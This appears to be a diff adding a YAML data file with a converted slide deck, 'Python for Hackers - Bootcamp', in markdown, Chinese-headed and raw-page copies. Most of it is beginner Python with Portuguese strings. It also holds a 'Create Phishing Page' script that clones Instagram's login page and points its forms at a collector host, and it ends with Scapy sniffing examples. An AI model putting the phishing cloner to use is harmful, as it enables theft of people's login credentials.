@@ -1,0 +1,1931 @@
+groups:
+- md: "# Python for Hackers - Bootcamp\n\nJoas Antonio\n\n[https://www.linkedin.com/in/joas-antonio-dos-santos](https://www.linkedin.com/in/joas-antonio-dos-santos)\n\
+    \nMy Channel YouTube\n\nPython bootcamp coming soon\n\n[https://www.youtube.com/channel/UCFvueUEWRfQ9qT9UmHCw_og](https://www.youtube.com/channel/UCFvueUEWRfQ9qT9UmHCw_og)\n\
+    \n![](img/6dcf992f0c6fe37f188e8199376fff92_0_0.png)\n\n## Part 1\n\n## Input Data\n\
+    \n```\nnome = str(input(\"Digite o seu Nome: \"))\nidade = int(input(\"Digite\
+    \ a sua idade: \"))\naltura = float(input(\"Digite a sua altura: \"))\nprint(nome)\n\
+    print(idade)\nprint(altura)\n```\n\n## Simple Calc\n\n```\nvar1 = float(input(\"\
+    Digite o primeiro valor: \"))\nvar2 = float(input(\"Digite o segundo valor: \"\
+    ))\n\nprint(\"1\",\"1\")\n\nprint('Soma: ', var1,'+',var2,'=', var1+var2)\nprint('Soma:\
+    \ ', var1,'-',var2,'=', var1-var2)\nprint('Soma: ', var1,'*',var2,'=', var1*var2)\n\
+    print('Soma: ', var1,'/',var2,'=', var1/var2)\nprint('Soma: ', var1,'**',var2,'=',\
+    \ var1**var2)\nprint('Soma: ', var1,'%',var2,'=', var1%var2)\n```\n\n## Types\
+    \ of Variables\n\n```\nnome = 'joas'\nidade = 20\naltura = 1.70\ncalculo = 5+2j\n\
+    verdade = False\n\ntipo_nome = type(nome)\ntipo_idade = type(idade)\ntipo_altura\
+    \ = type(altura)\ntipo_calculo = type(calculo)\ntipo_verdade = type(verdade)\n\
+    \nprint(tipo_nome)\nprint(tipo_idade)\nprint(tipo_altura)\nprint(tipo_calculo)\n\
+    print(tipo_verdade)\n```\n\n## List\n\n```\nlista = ['corsa', 'tesla', 123, True]\n\
+    print(lista)\n\nprint(len(lista))\nprint(type(lista))\n```\n\n## Dictionary\n\n\
+    ```\ndados = {\n    'Nome' : 'Joas',\n    'Endereco' : 'Av Paulista'\n    }\n\
+    dados['Idade'] = 25\nprint(dados)\n\nprint(type(dados))\n```\n\n## Tuple\n\n```\n\
+    times = ('corinthians', 'palmeiras', 'flamengo', 'vasco')\nprint(times[0])\nprint(type(times))\n\
+    ```\n\n## Conditional Structure\n\n```\nidade = 25\n\nif idade < 12:\n    print(\"\
+    Criança\")\nelif idade < 18:\n    print(\"Adolescente\")\nelif idade < 60:\n \
+    \   print(\"Adulto\")\nelse:\n    print(\"idoso\")\n\n#print(\"Joas, 'Jogador',\
+    \ 'proplayer'\"\"\"\"\"\"\"\"\")\n```\n\n## Logical Operators\n\n```\nnumero =\
+    \ 10\n\nif numero == 10:\n    print(\"O valor é igual 10\")\nif numero != 8:\n\
+    \    print(\"O valor é diferente de 10\")\nif numero < 11:\n    print(\"O valor\
+    \ é menor do que 11\")\nif numero > 5:\n    print(\"O valor é maior do que 5\"\
+    )\nif numero <= 11:\n    print(\"O valor é menor ou igual a 8\")\nif numero >=\
+    \ 10:\n    print(\"O valor é maior ou igual a 10\")\n\n#and\n#or\n#not\n```\n\n\
+    ## Logical Operators #2\n\n```\nvar1 = 10\nvar2 = 7\n\nif var1 > 3 and var2 >\
+    \ 1000:\n    print(\"As duas condições são verdadeiras\")\nif var1 > 11 or var2\
+    \ > 11:\n    print(\"Uma ou mais condições sao verdadeiras\")\nif not(var1 > 1117\
+    \ and var2 > 117):\n    print(\"Umas das condições é falsa\")\nelse:\n    print(\"\
+    Encerrando\")\n\n#print(\"Joas,'Jogador','proplayer'********\")\n```\n\n## Looping\
+    \ Structure\n\n```\n#for x in range(100):\n#    print(x)\n\ni = 0\nwhile True:\n\
+    \    print(i)\n    if i == 3000:\n        break\n    i += 100\n```\n\n## Create\
+    \ File\n\n```\nwith open('readme.txt', 'w') as f:\n    f.write('test')\n\nlines\
+    \ = ['Readme', 'Esse é um arquivo criado pelo python', 'dsdsd', 'Matheus', 'ls\
+    \ -lha']\nwith open('readme2.sh', 'w') as f:\n    for linha in lines:\n      \
+    \  f.write(linha)\n        f.write('\\n')\n\nmore_lines = ['add', 'the end']\n\
+    with open('readme2.txt', 'a') as f:\n    f.write('\\n'.join(more_lines))\n\nf\
+    \ = open(\"readme2.txt\", \"r\")\nprint(f.read())\n```\n\n## Simple Menu\n\n```\n\
+    while True:\n    print(\"programa básico\")\n    print(\"1 - Cadastro\\n\")\n\
+    \    print(\"2 - Criador\\n\")\n    menu = str(input(\"Digite a opcao desejada:\
+    \ \"))\n    if menu == \"1\":\n        print(\"\\nBem vindo ao sistema de cadastro\"\
+    )\n        nome = str(input(\"Digite o seu nome: \"))\n        print(nome)\n \
+    \       idade = int(input(\"Qual é a sua idade? \"))\n        print(idade)\n \
+    \       peso = float(input(\"Qual é o seu peso? \"))\n        print(peso)\n  \
+    \      print(f\"Seu nome é {nome}, sua idade é {idade} o seu peso é {peso}\")\n\
+    \    elif menu == \"2\":\n        print(\"\\n Curso Black Hat Python\")\n    else:\n\
+    \        print(\"Opção inexistente\")\n        break\n```\n\n## Part 2\n\n## Asynchronous\n\
+    \n```\nimport asyncio\nimport aiohttp\nimport time\n\nstart_time = time.time()\n\
+    \nasync def get_pokemon(session, url):\n    async with session.get(url) as resp:\n\
+    \        pokemon = await resp.json()\n        return pokemon['name']\n\nasync\
+    \ def main():\n    async with aiohttp.ClientSession() as session:\n        tasks\
+    \ = []\n        for number in range(1, 150):\n            url = f'https://pokeapi.co/api/v2/pokemon/{number}'\n\
+    \            tasks.append(asyncio.ensure_future(get_pokemon(session, url)))\n\n\
+    \        original_pokemon = await asyncio.gather(*tasks)\n        for pokemon\
+    \ in original_pokemon:\n            print(pokemon)\n\nasyncio.run(main())\nprint(\"\
+    %s Tempo percorrido\" % (time.time() - start_time))\n\n#async def hello_world():\n\
+    #    print(\"Hello...\")\n#    await asyncio.sleep(5)\n#    print(\"World\")\n\
+    #asyncio.run(hello_world())\n```\n\n## Class\n\n```\nclass animal:\n    atributo1\
+    \ = \"papagaio\"\n    atributo2 = \"cachorro\"\n\n    def funcao(self):\n    \
+    \    print(\"Esse animal é\", self.atributo1)\n        print(\"Esse animal é\"\
+    , self.atributo2)\n\nnomeanimal = animal()\n\nprint(nomeanimal.atributo2)\n```\n\
+    \n## Exception\n\n```\na = 12\nb = 0\ntry:\n    y = a/b\n    print(y)\nexcept\
+    \ ZeroDivisionError:\n    print(\"Erro na divisão por zero\")\n\nlista = [1,2,3,4]\n\
+    try:\n    parser = lista[6]\nexcept IndexError:\n    print(\"Erro na indexação,\
+    \ não existe esse valor especifico\")\nfinally:\n    print(\"Esta tudo bem\")\n\
+    ```\n\n## Function\n\n```\ndef helloworld(meunome, idade):\n    print(f'Olá {meunome},\
+    \ sua idade é {idade}')\ndef helloworld2(meunome2, idade2):\n    print(\"f'Olá\
+    \ {meunome2}, sua idade é {idade2}\")\nmeunome2 = input(\"blalbalbal\")\nidade2\
+    \ = input(\"hfehfhfhe\")\nmeunome = str(input(\"Digite o seu nome: \"))\nidade\
+    \ = input(\"Digite a sua idade: \")\nhelloworld(meunome, idade)\nhelloworld2(meunome2,\
+    \ idade2)\n\ndef calcular_pagamento(qtdhoras, valorhora, qtdtaxas):\n    horas\
+    \ = float(qtdhoras)\n    impostos = float(valorhora)\n    taxas = float(qtdtaxas)\n\
+    \    if horas <= 40:\n        salario = horas*impostos\n    elif horas >= 60:\n\
+    \        salario = horas*impostos\n    elif horas == 50:\n        salario = horas*impostos*taxas\n\
+    \    else:\n        horas_extras = horas * 40\n        salario = 40*impostos(horas_extras*(1.5*impostos))\n\
+    \    return salario\n\nhoras = input(\"Digite as horas trabalhadas: \")\nimpostos\
+    \ = input(\"Digite os impostos: \")\ntaxas = input(\"Digite os valores das taxas:\
+    \ \")\ntotal = calcular_pagamento(horas, impostos, taxas)\nprint(\"O valor do\
+    \ seu salário é\", total)\n```\n\n## Create Phishing Page\n\n```\nfrom bs4 import\
+    \ BeautifulSoup\nimport requests\n\nURL = \"http://www.instagram.com\"\nresposta\
+    \ = requests.get(URL)\n\nbs = BeautifulSoup(resposta.text, \"lxml\")\n\nformularios\
+    \ = bs.find_all(\"form\")\n\nfor formulario in formularios:\n    formulario[\"\
+    action\"] = \"http://10.0.0.115:8080\"\n\nwith open(\"index.html\", \"w\") as\
+    \ pagina:\n    pagina.write(str(bs))\nprint(\"Pagina foi clonada\")\n```\n\n##\
+    \ Create GUI with Tkinter\n\n```\nimport tkinter as tk\n\nroot= tk.Tk()\n\ncanvas1\
+    \ = tk.Canvas(root, width = 300, height = 300)\ncanvas1.pack()\n\ndef hello ():\n\
+    \    label1 = tk.Label(root, text= 'Hello World!', fg='blue', font=('helvetica',\
+    \ 12, 'bold'))\n    canvas1.create_window(150, 200, window=label1)\n\nbutton1\
+    \ = tk.Button(text='Click Me', command=hello, bg='brown',fg='white')\ncanvas1.create_window(150,\
+    \ 150, window=button1)\n\nroot.mainloop()\n```\n\n## Scapy Example\n\n```\n>>>\
+    \ sniff(count=4)\n<Sniffed: TCP:4 UDP:0 ICMP:0 Other:0>\n>>> a = _\n>>> a.summary()\n\
+    Ether / IP / TCP 10.0.0.115:50778 > 69.16.175.42:https A / Raw\nEther / IP / TCP\
+    \ 10.0.0.115:55572 > 72.25.64.32:https A / Raw\nEther / IP / TCP 69.16.175.42:https\
+    \ > 10.0.0.115:50778 A\nEther / IP / TCP 10.0.0.115:50155 > 52.6.25.218:https\
+    \ A / Raw\n>>>\n```\n\n```\n>>> sniff(count=4, prn=lambda x: x.summary())\nEther\
+    \ / IP / TCP 23.23.190.22:https > 10.0.0.115:50826 SA\nEther / IP / TCP 23.23.190.22:https\
+    \ > 10.0.0.115:50824 PA / Raw\nEther / IP / TCP 23.23.190.22:https > 10.0.0.115:50825\
+    \ PA / Raw\nEther / IP / TCP 10.0.0.115:50826 > 23.23.190.22:https A\n<Sniffed:\
+    \ TCP:4 UDP:0 ICMP:0 Other:0>\n>>>\n```\n\n```\n>>> sniff(iface=\"eth0\", prn=lambda\
+    \ x: x.summary())\n```"
+  mdcn: "# 面向黑客的Python - 训练营\n\nJoas Antonio\n\n[https://www.linkedin.com/in/joas-antonio-dos-santos](https://www.linkedin.com/in/joas-antonio-dos-santos)\n\
+    \n我的YouTube频道\n\nPython训练营即将推出\n\n[https://www.youtube.com/channel/UCFvueUEWRfQ9qT9UmHCw_og](https://www.youtube.com/channel/UCFvueUEWRfQ9qT9UmHCw_og)\n\
+    \n![](img/6dcf992f0c6fe37f188e8199376fff92_0_0.png)\n\n## 第一部分\n\n## 输入数据\n\n\
+    ```\nnome = str(input(\"Digite o seu Nome: \"))\nidade = int(input(\"Digite a\
+    \ sua idade: \"))\naltura = float(input(\"Digite a sua altura: \"))\nprint(nome)\n\
+    print(idade)\nprint(altura)\n```\n\n## 简单计算\n\n```\nvar1 = float(input(\"Digite\
+    \ o primeiro valor: \"))\nvar2 = float(input(\"Digite o segundo valor: \"))\n\n\
+    print(\"1\",\"1\")\n\nprint('Soma: ', var1,'+',var2,'=', var1+var2)\nprint('Soma:\
+    \ ', var1,'-',var2,'=', var1-var2)\nprint('Soma: ', var1,'*',var2,'=', var1*var2)\n\
+    print('Soma: ', var1,'/',var2,'=', var1/var2)\nprint('Soma: ', var1,'**',var2,'=',\
+    \ var1**var2)\nprint('Soma: ', var1,'%',var2,'=', var1%var2)\n```\n\n## 变量类型\n\
+    \n```\nnome = 'joas'\nidade = 20\naltura = 1.70\ncalculo = 5+2j\nverdade = False\n\
+    \ntipo_nome = type(nome)\ntipo_idade = type(idade)\ntipo_altura = type(altura)\n\
+    tipo_calculo = type(calculo)\ntipo_verdade = type(verdade)\n\nprint(tipo_nome)\n\
+    print(tipo_idade)\nprint(tipo_altura)\nprint(tipo_calculo)\nprint(tipo_verdade)\n\
+    ```\n\n## 列表\n\n```\nlista = ['corsa', 'tesla', 123, True]\nprint(lista)\n\nprint(len(lista))\n\
+    print(type(lista))\n```\n\n## 字典\n\n```\ndados = {\n    'Nome' : 'Joas',\n   \
+    \ 'Endereco' : 'Av Paulista'\n    }\ndados['Idade'] = 25\nprint(dados)\n\nprint(type(dados))\n\
+    ```\n\n## 元组\n\n```\ntimes = ('corinthians', 'palmeiras', 'flamengo', 'vasco')\n\
+    print(times[0])\nprint(type(times))\n```\n\n## 条件结构\n\n```\nidade = 25\n\nif idade\
+    \ < 12:\n    print(\"Criança\")\nelif idade < 18:\n    print(\"Adolescente\")\n\
+    elif idade < 60:\n    print(\"Adulto\")\nelse:\n    print(\"idoso\")\n\n#print(\"\
+    Joas, 'Jogador', 'proplayer'\"\"\"\"\"\"\"\"\")\n```\n\n## 逻辑运算符\n\n```\nnumero\
+    \ = 10\n\nif numero == 10:\n    print(\"O valor é igual 10\")\nif numero != 8:\n\
+    \    print(\"O valor é diferente de 10\")\nif numero < 11:\n    print(\"O valor\
+    \ é menor do que 11\")\nif numero > 5:\n    print(\"O valor é maior do que 5\"\
+    )\nif numero <= 11:\n    print(\"O valor é menor ou igual a 8\")\nif numero >=\
+    \ 10:\n    print(\"O valor é maior ou igual a 10\")\n\n#and\n#or\n#not\n```\n\n\
+    ## 逻辑运算符 #2\n\n```\nvar1 = 10\nvar2 = 7\n\nif var1 > 3 and var2 > 1000:\n    print(\"\
+    As duas condições são verdadeiras\")\nif var1 > 11 or var2 > 11:\n    print(\"\
+    Uma ou mais condições sao verdadeiras\")\nif not(var1 > 1117 and var2 > 117):\n\
+    \    print(\"Umas das condições é falsa\")\nelse:\n    print(\"Encerrando\")\n\
+    \n#print(\"Joas,'Jogador','proplayer'********\")\n```\n\n## 循环结构\n\n```\n#for\
+    \ x in range(100):\n#    print(x)\n\ni = 0\nwhile True:\n    print(i)\n    if\
+    \ i == 3000:\n        break\n    i += 100\n```\n\n## 创建文件\n\n```\nwith open('readme.txt',\
+    \ 'w') as f:\n    f.write('test')\n\nlines = ['Readme', 'Esse é um arquivo criado\
+    \ pelo python', 'dsdsd', 'Matheus', 'ls -lha']\nwith open('readme2.sh', 'w') as\
+    \ f:\n    for linha in lines:\n        f.write(linha)\n        f.write('\\n')\n\
+    \nmore_lines = ['add', 'the end']\nwith open('readme2.txt', 'a') as f:\n    f.write('\\\
+    n'.join(more_lines))\n\nf = open(\"readme2.txt\", \"r\")\nprint(f.read())\n```\n\
+    \n## 简单菜单\n\n```\nwhile True:\n    print(\"programa básico\")\n    print(\"1 -\
+    \ Cadastro\\n\")\n    print(\"2 - Criador\\n\")\n    menu = str(input(\"Digite\
+    \ a opcao desejada: \"))\n    if menu == \"1\":\n        print(\"\\nBem vindo\
+    \ ao sistema de cadastro\")\n        nome = str(input(\"Digite o seu nome: \"\
+    ))\n        print(nome)\n        idade = int(input(\"Qual é a sua idade? \"))\n\
+    \        print(idade)\n        peso = float(input(\"Qual é o seu peso? \"))\n\
+    \        print(peso)\n        print(f\"Seu nome é {nome}, sua idade é {idade}\
+    \ o seu peso é {peso}\")\n    elif menu == \"2\":\n        print(\"\\n Curso Black\
+    \ Hat Python\")\n    else:\n        print(\"Opção inexistente\")\n        break\n\
+    ```\n\n## 第二部分\n\n## 异步\n\n```\nimport asyncio\nimport aiohttp\nimport time\n\n\
+    start_time = time.time()\n\nasync def get_pokemon(session, url):\n    async with\
+    \ session.get(url) as resp:\n        pokemon = await resp.json()\n        return\
+    \ pokemon['name']\n\nasync def main():\n    async with aiohttp.ClientSession()\
+    \ as session:\n        tasks = []\n        for number in range(1, 150):\n    \
+    \        url = f'https://pokeapi.co/api/v2/pokemon/{number}'\n            tasks.append(asyncio.ensure_future(get_pokemon(session,\
+    \ url)))\n\n        original_pokemon = await asyncio.gather(*tasks)\n        for\
+    \ pokemon in original_pokemon:\n            print(pokemon)\n\nasyncio.run(main())\n\
+    print(\"%s Tempo percorrido\" % (time.time() - start_time))\n\n#async def hello_world():\n\
+    #    print(\"Hello...\")\n#    await asyncio.sleep(5)\n#    print(\"World\")\n\
+    #asyncio.run(hello_world())\n```\n\n## 类\n\n```\nclass animal:\n    atributo1\
+    \ = \"papagaio\"\n    atributo2 = \"cachorro\"\n\n    def funcao(self):\n    \
+    \    print(\"Esse animal é\", self.atributo1)\n        print(\"Esse animal é\"\
+    , self.atributo2)\n\nnomeanimal = animal()\n\nprint(nomeanimal.atributo2)\n```\n\
+    \n## 异常\n\n```\na = 12\nb = 0\ntry:\n    y = a/b\n    print(y)\nexcept ZeroDivisionError:\n\
+    \    print(\"Erro na divisão por zero\")\n\nlista = [1,2,3,4]\ntry:\n    parser\
+    \ = lista[6]\nexcept IndexError:\n    print(\"Erro na indexação, não existe esse\
+    \ valor especifico\")\nfinally:\n    print(\"Esta tudo bem\")\n```\n\n## 函数\n\n\
+    ```\ndef helloworld(meunome, idade):\n    print(f'Olá {meunome}, sua idade é {idade}')\n\
+    def helloworld2(meunome2, idade2):\n    print(\"f'Olá {meunome2}, sua idade é\
+    \ {idade2}\")\nmeunome2 = input(\"blalbalbal\")\nidade2 = input(\"hfehfhfhe\"\
+    )\nmeunome = str(input(\"Digite o seu nome: \"))\nidade = input(\"Digite a sua\
+    \ idade: \")\nhelloworld(meunome, idade)\nhelloworld2(meunome2, idade2)\n\ndef\
+    \ calcular_pagamento(qtdhoras, valorhora, qtdtaxas):\n    horas = float(qtdhoras)\n\
+    \    impostos = float(valorhora)\n    taxas = float(qtdtaxas)\n    if horas <=\
+    \ 40:\n        salario = horas*impostos\n    elif horas >= 60:\n        salario\
+    \ = horas*impostos\n    elif horas == 50:\n        salario = horas*impostos*taxas\n\
+    \    else:\n        horas_extras = horas * 40\n        salario = 40*impostos(horas_extras*(1.5*impostos))\n\
+    \    return salario\n\nhoras = input(\"Digite as horas trabalhadas: \")\nimpostos\
+    \ = input(\"Digite os impostos: \")\ntaxas = input(\"Digite os valores das taxas:\
+    \ \")\ntotal = calcular_pagamento(horas, impostos, taxas)\nprint(\"O valor do\
+    \ seu salário é\", total)\n```\n\n## 创建钓鱼页面\n\n```\nfrom bs4 import BeautifulSoup\n\
+    import requests\n\nURL = \"http://www.instagram.com\"\nresposta = requests.get(URL)\n\
+    \nbs = BeautifulSoup(resposta.text, \"lxml\")\n\nformularios = bs.find_all(\"\
+    form\")\n\nfor formulario in formularios:\n    formulario[\"action\"] = \"http://10.0.0.115:8080\"\
+    \n\nwith open(\"index.html\", \"w\") as pagina:\n    pagina.write(str(bs))\nprint(\"\
+    Pagina foi clonada\")\n```\n\n## 使用Tkinter创建图形用户界面\n\n```\nimport tkinter as tk\n\
+    \nroot= tk.Tk()\n\ncanvas1 = tk.Canvas(root, width = 300, height = 300)\ncanvas1.pack()\n\
+    \ndef hello ():\n    label1 = tk.Label(root, text= 'Hello World!', fg='blue',\
+    \ font=('helvetica', 12, 'bold'))\n    canvas1.create_window(150, 200, window=label1)\n\
+    \nbutton1 = tk.Button(text='Click Me', command=hello, bg='brown',fg='white')\n\
+    canvas1.create_window(150, 150, window=button1)\n\nroot.mainloop()\n```\n\n##\
+    \ Scapy示例\n\n```\n>>> sniff(count=4)\n<Sniffed: TCP:4 UDP:0 ICMP:0 Other:0>\n\
+    >>> a = _\n>>> a.summary()\nEther / IP / TCP 10.0.0.115:50778 > 69.16.175.42:https\
+    \ A / Raw\nEther / IP / TCP 10.0.0.115:55572 > 72.25.64.32:https A / Raw\nEther\
+    \ / IP / TCP 69.16.175.42:https > 10.0.0.115:50778 A\nEther / IP / TCP 10.0.0.115:50155\
+    \ > 52.6.25.218:https A / Raw\n>>>\n```\n\n```\n>>> sniff(count=4, prn=lambda\
+    \ x: x.summary())\nEther / IP / TCP 23.23.190.22:https > 10.0.0.115:50826 SA\n\
+    Ether / IP / TCP 23.23.190.22:https > 10.0.0.115:50824 PA / Raw\nEther / IP /\
+    \ TCP 23.23.190.22:https > 10.0.0.115:50825 PA / Raw\nEther / IP / TCP 10.0.0.115:50826\
+    \ > 23.23.190.22:https A\n<Sniffed: TCP:4 UDP:0 ICMP:0 Other:0>\n>>>\n```\n\n\
+    ```\n>>> sniff(iface=\"eth0\", prn=lambda x: x.summary())\n```"
+  merge: -1
+  raw:
+  - '[PAGE 0]
+
+
+    # Python for Hackers - Bootcamp
+
+
+    Joas Antonio
+
+
+    [https://www.linkedin.com/in/joas-antonio-dos-santos](https://www.linkedin.com/in/joas-antonio-dos-santos)
+
+
+    My Channel YouTube
+
+
+    Python bootcamp coming soon
+
+
+    [https://www.youtube.com/channel/UCFvueUEWRfQ9qT9UmHCw_og](https://www.youtube.com/channel/UCFvueUEWRfQ9qT9UmHCw_og)
+
+
+    ![](img/6dcf992f0c6fe37f188e8199376fff92_0_0.png)'
+  - '[PAGE 1]
+
+
+    # Part 1'
+  - '[PAGE 2]
+
+
+    # Input Data
+
+
+    ```
+
+    nome = str(input("Digite o seu Nome: "))
+
+    idade = int(input("Digite a sua idade: "))
+
+    altura = float(input("Digite a sua altura: "))
+
+    print(nome)
+
+    print(idade)
+
+    print(altura)
+
+    ```'
+  - '[PAGE 3]
+
+
+    # Simple Calc
+
+
+    ```
+
+    var1 = float(input("Digite o primeiro valor: "))
+
+    var2 = float(input("Digite o segundo valor: "))
+
+
+    print("1","1")
+
+
+    print(''Soma: '', var1,''+'',var2,''='', var1+var2)
+
+    print(''Soma: '', var1,''-'',var2,''='', var1-var2)
+
+    print(''Soma: '', var1,''*'',var2,''='', var1*var2)
+
+    print(''Soma: '', var1,''/'',var2,''='', var1/var2)
+
+    print(''Soma: '', var1,''**'',var2,''='', var1**var2)
+
+    print(''Soma: '', var1,''%'',var2,''='', var1%var2)
+
+    ```'
+  - '[PAGE 4]
+
+
+    # Types of Variables
+
+
+    ```
+
+    nome = ''joas''
+
+    idade = 20
+
+    altura = 1.70
+
+    calculo = 5+2j
+
+    verdade = False
+
+
+    tipo_nome = type(nome)
+
+    tipo_idade = type(idade)
+
+    tipo_altura = type(altura)
+
+    tipo_calculo = type(calculo)
+
+    tipo_verdade = type(verdade)
+
+
+    print(tipo_nome)
+
+    print(tipo_idade)
+
+    print(tipo_altura)
+
+    print(tipo_calculo)
+
+    print(tipo_verdade)
+
+    ```'
+  - '[PAGE 5]
+
+
+    # List
+
+
+    ```
+
+    lista = [''corsa'', ''tesla'', 123, True]
+
+    print(lista)
+
+
+    print(len(lista))
+
+    print(type(lista))
+
+    ```'
+  - "[PAGE 6]\n\n# Dictionary\n\n```\ndados = {\n    'Nome' : 'Joas',\n    'Endereco'\
+    \ : 'Av Paulista'\n    }\ndados['Idade'] = 25\nprint(dados)\n\nprint(type(dados))\n\
+    ```"
+  - '[PAGE 7]
+
+
+    # Tuple
+
+
+    ```
+
+    times = (''corinthians'', ''palmeiras'', ''flamengo'', ''vasco'')
+
+    print(times[0])
+
+    print(type(times))
+
+    ```'
+  - "[PAGE 8]\n\n# Conditional Structure\n\n```\nidade = 25\n\nif idade < 12:\n  \
+    \  print(\"Criança\")\nelif idade < 18:\n    print(\"Adolescente\")\nelif idade\
+    \ < 60:\n    print(\"Adulto\")\nelse:\n    print(\"idoso\")\n\n#print(\"Joas,\
+    \ 'Jogador', 'proplayer'\"\"\"\"\"\"\"\"\")\n```"
+  - "[PAGE 9]\n\n# Logical Operators\n\n```\nnumero = 10\n\nif numero == 10:\n   \
+    \ print(\"O valor é igual 10\")\nif numero != 8:\n    print(\"O valor é diferente\
+    \ de 10\")\nif numero < 11:\n    print(\"O valor é menor do que 11\")\nif numero\
+    \ > 5:\n    print(\"O valor é maior do que 5\")\nif numero <= 11:\n    print(\"\
+    O valor é menor ou igual a 8\")\nif numero >= 10:\n    print(\"O valor é maior\
+    \ ou igual a 10\")\n\n#and\n#or\n#not\n```"
+  - "[PAGE 10]\n\n# Logical Operators #2\n\n```\nvar1 = 10\nvar2 = 7\n\nif var1 >\
+    \ 3 and var2 > 1000:\n    print(\"As duas condições são verdadeiras\")\nif var1\
+    \ > 11 or var2 > 11:\n    print(\"Uma ou mais condições sao verdadeiras\")\nif\
+    \ not(var1 > 1117 and var2 > 117):\n    print(\"Umas das condições é falsa\")\n\
+    else:\n    print(\"Encerrando\")\n\n#print(\"Joas,'Jogador','proplayer'********\"\
+    )\n```"
+  - "[PAGE 11]\n\n# Looping Structure\n\n```\n#for x in range(100):\n#    print(x)\n\
+    \ni = 0\nwhile True:\n    print(i)\n    if i == 3000:\n        break\n    i +=\
+    \ 100\n```"
+  - "[PAGE 12]\n\n# Create File\n\n```\nwith open('readme.txt', 'w') as f:\n    f.write('test')\n\
+    \nlines = ['Readme', 'Esse é um arquivo criado pelo python', 'dsdsd', 'Matheus',\
+    \ 'ls -lha']\nwith open('readme2.sh', 'w') as f:\n    for linha in lines:\n  \
+    \      f.write(linha)\n        f.write('\\n')\n\nmore_lines = ['add', 'the end']\n\
+    with open('readme2.txt', 'a') as f:\n    f.write('\\n'.join(more_lines))\n\nf\
+    \ = open(\"readme2.txt\", \"r\")\nprint(f.read())\n```"
+  - "[PAGE 13]\n\n# Simple Menu\n\n```\nwhile True:\n    print(\"programa básico\"\
+    )\n    print(\"1 - Cadastro\\n\")\n    print(\"2 - Criador\\n\")\n    menu = str(input(\"\
+    Digite a opcao desejada: \"))\n    if menu == \"1\":\n        print(\"\\nBem vindo\
+    \ ao sistema de cadastro\")\n        nome = str(input(\"Digite o seu nome: \"\
+    ))\n        print(nome)\n        idade = int(input(\"Qual é a sua idade? \"))\n\
+    \        print(idade)\n        peso = float(input(\"Qual é o seu peso? \"))\n\
+    \        print(peso)\n        print(f\"Seu nome é {nome}, sua idade é {idade}\
+    \ o seu peso é {peso}\")\n    elif menu == \"2\":\n        print(\"\\n Curso Black\
+    \ Hat Python\")\n    else:\n        print(\"Opção inexistente\")\n        break\n\
+    ```"
+  - '[PAGE 14]
+
+
+    # Part 2'
+  - "[PAGE 15]\n\n# Asynchronous\n\n```\nimport asyncio\nimport aiohttp\nimport time\n\
+    \nstart_time = time.time()\n\nasync def get_pokemon(session, url):\n    async\
+    \ with session.get(url) as resp:\n        pokemon = await resp.json()\n      \
+    \  return pokemon['name']\n\nasync def main():\n    async with aiohttp.ClientSession()\
+    \ as session:\n        tasks = []\n        for number in range(1, 150):\n    \
+    \        url = f'https://pokeapi.co/api/v2/pokemon/{number}'\n            tasks.append(asyncio.ensure_future(get_pokemon(session,\
+    \ url)))\n\n        original_pokemon = await asyncio.gather(*tasks)\n        for\
+    \ pokemon in original_pokemon:\n            print(pokemon)\n\nasyncio.run(main())\n\
+    print(\"%s Tempo percorrido\" % (time.time() - start_time))\n\n#async def hello_world():\n\
+    #    print(\"Hello...\")\n#    await asyncio.sleep(5)\n#    print(\"World\")\n\
+    #asyncio.run(hello_world())\n```"
+  - "[PAGE 16]\n\n# Class\n\n```\nclass animal:\n    atributo1 = \"papagaio\"\n  \
+    \  atributo2 = \"cachorro\"\n\n    def funcao(self):\n        print(\"Esse animal\
+    \ é\", self.atributo1)\n        print(\"Esse animal é\", self.atributo2)\n\nnomeanimal\
+    \ = animal()\n\nprint(nomeanimal.atributo2)\n```"
+  - "[PAGE 17]\n\n# Exception\n\n```\na = 12\nb = 0\ntry:\n    y = a/b\n    print(y)\n\
+    except ZeroDivisionError:\n    print(\"Erro na divisão por zero\")\n\nlista =\
+    \ [1,2,3,4]\ntry:\n    parser = lista[6]\nexcept IndexError:\n    print(\"Erro\
+    \ na indexação, não existe esse valor especifico\")\nfinally:\n    print(\"Esta\
+    \ tudo bem\")\n```"
+  - "[PAGE 18]\n\n# Function\n\n```\ndef helloworld(meunome, idade):\n    print(f'Olá\
+    \ {meunome}, sua idade é {idade}')\ndef helloworld2(meunome2, idade2):\n    print(\"\
+    f'Olá {meunome2}, sua idade é {idade2}\")\nmeunome2 = input(\"blalbalbal\")\n\
+    idade2 = input(\"hfehfhfhe\")\nmeunome = str(input(\"Digite o seu nome: \"))\n\
+    idade = input(\"Digite a sua idade: \")\nhelloworld(meunome, idade)\nhelloworld2(meunome2,\
+    \ idade2)\n\ndef calcular_pagamento(qtdhoras, valorhora, qtdtaxas):\n    horas\
+    \ = float(qtdhoras)\n    impostos = float(valorhora)\n    taxas = float(qtdtaxas)\n\
+    \    if horas <= 40:\n        salario = horas*impostos\n    elif horas >= 60:\n\
+    \        salario = horas*impostos\n    elif horas == 50:\n        salario = horas*impostos*taxas\n\
+    \    else:\n        horas_extras = horas * 40\n        salario = 40*impostos(horas_extras*(1.5*impostos))\n\
+    \    return salario\n\nhoras = input(\"Digite as horas trabalhadas: \")\nimpostos\
+    \ = input(\"Digite os impostos: \")\ntaxas = input(\"Digite os valores das taxas:\
+    \ \")\ntotal = calcular_pagamento(horas, impostos, taxas)\nprint(\"O valor do\
+    \ seu salário é\", total)\n```"
+  - "[PAGE 19]\n\n# Create Phishing Page\n\n```\nfrom bs4 import BeautifulSoup\nimport\
+    \ requests\n\nURL = \"http://www.instagram.com\"\nresposta = requests.get(URL)\n\
+    \nbs = BeautifulSoup(resposta.text, \"lxml\")\n\nformularios = bs.find_all(\"\
+    form\")\n\nfor formulario in formularios:\n    formulario[\"action\"] = \"http://10.0.0.115:8080\"\
+    \n\nwith open(\"index.html\", \"w\") as pagina:\n    pagina.write(str(bs))\nprint(\"\
+    Pagina foi clonada\")\n```"
+  - "[PAGE 20]\n\n# Create GUI with Tkinter\n\n```\nimport tkinter as tk\n\nroot=\
+    \ tk.Tk()\n\ncanvas1 = tk.Canvas(root, width = 300, height = 300)\ncanvas1.pack()\n\
+    \ndef hello ():\n    label1 = tk.Label(root, text= 'Hello World!', fg='blue',\
+    \ font=('helvetica', 12, 'bold'))\n    canvas1.create_window(150, 200, window=label1)\n\
+    \nbutton1 = tk.Button(text='Click Me', command=hello, bg='brown',fg='white')\n\
